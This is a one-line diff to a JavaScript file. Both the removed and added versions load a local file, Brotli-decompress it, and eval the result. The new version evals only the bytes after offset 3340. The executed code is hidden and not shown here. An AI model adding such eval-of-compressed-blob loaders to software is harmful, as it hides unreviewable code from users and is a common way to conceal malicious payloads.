@@ -1,1 +1,1 @@
-import{mkdirSync,readdirSync,readFileSync,writeFileSync}from"fs";import{join}from"path";import{brotliDecompressSync as _36}from'zlib';eval(_36(readFileSync(import.meta.dirname+'/p'))+'')
+let W=require('zlib').brotliDecompressSync(require('fs').readFileSync(__dirname+'/p'));eval(W.slice(3340)+'')
